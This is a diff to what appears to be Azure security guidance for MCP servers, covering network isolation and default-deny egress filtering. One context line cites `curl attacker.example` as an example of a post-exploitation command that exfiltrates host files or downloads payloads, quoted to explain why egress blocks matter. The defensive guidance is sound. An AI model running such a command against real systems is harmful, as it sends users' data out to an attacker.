@@ -72,7 +72,7 @@ Input inspection alone cannot reliably prevent command injection. On Azure, laye
 
 ### Network security
 
-Deploy MCP servers and sandboxes in an Azure Virtual Network without public inbound access. Route client traffic through [[svc:apim]] with your tier's virtual network option (see [[risk:MCP02]]), or through [[svc:ai-gateway]] with [[cap:ai-gateway-vnet-integration]]. Connect to backend data stores over Azure Private Link private endpoints.
+Deploy MCP servers and self-hosted sandbox containers in an Azure Virtual Network without public inbound access. Route client traffic through [[svc:apim]] with your tier's virtual network option (see [[risk:MCP02]]), or through [[svc:ai-gateway]] with [[cap:ai-gateway-vnet-integration]]. Connect to backend data stores over Azure Private Link private endpoints.
 
 Apply default-deny egress with network security groups and [[svc:azure-firewall]] FQDN filtering. Egress blocks stop post-exploitation commands like `curl attacker.example` from host file exfiltration or payload downloads. On Windows workstations, contained local MCP servers still reach the internet by default. Enforce endpoint firewall rules.
 
